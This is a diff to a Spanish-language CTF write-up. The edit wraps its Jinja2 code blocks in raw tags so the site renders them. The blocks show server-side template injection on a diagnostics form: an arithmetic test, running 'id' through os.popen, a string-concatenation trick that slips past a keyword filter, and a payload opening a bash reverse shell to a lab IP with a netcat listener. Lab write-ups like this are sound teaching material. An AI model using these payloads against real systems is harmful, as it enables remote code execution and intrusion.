@@ -204,17 +204,21 @@ Si recordamos en el aviso que encontramos previamente indica que `/diagnostics` 
 
 Efectivamente vemos que el formulario solicita un token, pero también vemos que permite el envío de variables `jinja`, lo que nos permite ver si podemos ejecutar código y tratar de obtener una shell inversa para conectarnos a la maquina victima, realizamos una prueba enviando: 
 
-```
+{% raw %}
+```jinja2
 {{6*3}}
 ```
+{% endraw %}
 
 ![enum]({{'/assets/img/pulse/06-navegador.png'|relative_url}})
 
 Vemos que se ejecuta el código de forma satisfactoria, tratamos de ver si devuelve el id del usuario que utiliza el sitio web.
 
-```
+{% raw %}
+```jinja2
 {{os.popen("id").read()}}
 ```
+{% endraw %}
 
 ![enum]({{'/assets/img/pulse/07-navegador.png'|relative_url}})
 
@@ -235,9 +239,11 @@ Como vemos da un error, seguramente el sistema esta configurado para detectar es
 
 Para saltarnos este filtro podemos utilizar las técnicas de <mark>Ofuscación de Payloads y Evasión de Filtros (Filter Bypass)</mark>, se puede fragmentar la palabra utilizando el operador de concatenación de Jinja (`~`) o simplemente uniendo cadenas consecutivas, por ejemplo: `object['pop' ~ 'en']`.
 
-```
+{% raw %}
+```jinja2
 {{ cycler.__init__.__globals__['o'~'s']['p'~'open']('id')['re'+'ad']() }}
 ```
+{% endraw %}
 
 ![enum]({{'/assets/img/pulse/08-navegador.png'|relative_url}})
 
@@ -251,9 +257,11 @@ nc -lvnp 4443
 
 Plantilla `jinja`
 
-```
+{% raw %}
+```jinja2
 {{ cycler.__init__.__globals__['o'~'s']['p'~'open']('bash -c "bash -i >& /dev/tcp/10.20.2.4/4443 0>&1"')['re'~'ad']() }}
 ```
+{% endraw %}
 
 ```
 listening on [any] 4443 ...
